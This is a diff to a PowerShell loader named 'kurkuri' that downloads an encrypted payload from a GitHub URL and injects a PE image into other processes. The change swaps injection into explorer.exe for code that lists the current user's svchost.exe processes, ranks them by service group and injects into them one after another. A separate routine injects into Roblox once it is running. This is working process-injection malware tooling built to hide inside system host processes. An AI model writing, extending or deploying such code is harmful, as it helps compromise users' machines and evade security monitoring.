@@ -4,7 +4,7 @@ $LocalPayload = ''
 $PayloadUrl = 'https://raw.githubusercontent.com/b9xr/kurkuri/main/payload.enc'
 $LicUrl = 'https://raw.githubusercontent.com/b9xr/kurkuri/main/lic.json'
 $Key = ''
-$LoaderRev = 'kurkuri-rev-20261229-014516'
+$LoaderRev = 'kurkuri-rev-20261229-020507'
 $WatchSecs = 300
 for ($ai = 0; $ai -lt $args.Count; $ai++) {
     $tok = [string]$args[$ai]
@@ -1136,16 +1136,36 @@ function New-HostConfig([byte[]]$payload) {
     try { $acc.Flush() } catch { }
 }
 
-function Get-ShellPid {
-    $sp = [uint32]0
-    try { $sp = [Kurkuri.Native]::ShellPid() } catch { $sp = [uint32]0 }
-    if ($sp -eq 0) {
-        try {
-            $e = Get-Process -Name explorer -ErrorAction SilentlyContinue | Where-Object { $_.MainWindowHandle -ne 0 } | Select-Object -First 1
-            if ($e) { $sp = [uint32]$e.Id }
-        } catch { }
-    }
-    return $sp
+function Get-SvchostTargets {
+    $list = @()
+    try {
+        $mySid = [Security.Principal.WindowsIdentity]::GetCurrent().User.Value
+        $sid = [Diagnostics.Process]::GetCurrentProcess().SessionId
+        $sysDir = [Environment]::SystemDirectory
+        if (-not $sysDir) { $sysDir = Join-Path $env:SystemRoot 'System32' }
+        $sysPath = (Join-Path $sysDir 'svchost.exe')
+        $all = @(Get-CimInstance Win32_Process -Filter "Name='svchost.exe'" -ErrorAction Stop)
+        $rows = @()
+        foreach ($p in $all) {
+            try {
+                if ([int]$p.SessionId -ne [int]$sid) { continue }
+                $path = [string]$p.ExecutablePath
+                if (-not $path) { continue }
+                if (-not $path.Equals($sysPath, [StringComparison]::OrdinalIgnoreCase)) { continue }
+                $own = Invoke-CimMethod -InputObject $p -MethodName GetOwnerSid -ErrorAction Stop
+                if (-not $own -or ([string]$own.Sid) -ne $mySid) { continue }
+                $cmd = [string]$p.CommandLine
+                $rank = 6
+                if ($cmd -match '-k\s+UnistackSvcGroup') { $rank = 0 }
+                elseif ($cmd -match '-k\s+UdkSvcGroup') { $rank = 1 }
+                elseif ($cmd -match '-k\s+LocalService') { $rank = 2 }
+                elseif ($cmd -match '-k\s+ClipboardSvcGroup') { $rank = 4 }
+                $rows += [pscustomobject]@{ Pid = [uint32]$p.ProcessId; Rank = $rank }
+            } catch { }
+        }
+        $list = @($rows | Sort-Object Rank, Pid | ForEach-Object { [uint32]$_.Pid })
+    } catch { $list = @() }
+    return $list
 }
 
 function Test-RobloxLive {
@@ -1168,15 +1188,22 @@ function Wait-RobloxLive([int]$ms) {
 }
 
 function Start-DeskInject([byte[]]$pe) {
-    $sp = Get-ShellPid
-    if ($sp -eq 0) { return $false }
-    try {
-        if ([Kurkuri.Native]::Live($sp)) { return $true }
-    } catch { }
-    $ok = $false
-    try { $ok = [Kurkuri.Core]::Inject($sp, $pe) } catch { $ok = $false }
-    if (-not $ok) { return $false }
-    try { return [Kurkuri.Native]::WaitLive($sp, 8000) } catch { return $false }
+    $targets = @(Get-SvchostTargets)
+    if ($targets.Count -eq 0) { return $false }
+    foreach ($tpid in $targets) {
+        try {
+            if ([Kurkuri.Native]::Live([uint32]$tpid)) { return $true }
+        } catch { }
+    }
+    foreach ($tpid in $targets) {
+        $ok = $false
+        try { $ok = [Kurkuri.Core]::Inject([uint32]$tpid, $pe) } catch { $ok = $false }
+        if (-not $ok) { continue }
+        try {
+            if ([Kurkuri.Native]::WaitLive([uint32]$tpid, 8000)) { return $true }
+        } catch { }
+    }
+    return $false
 }
 
 function Start-RobloxInject([byte[]]$pe) {
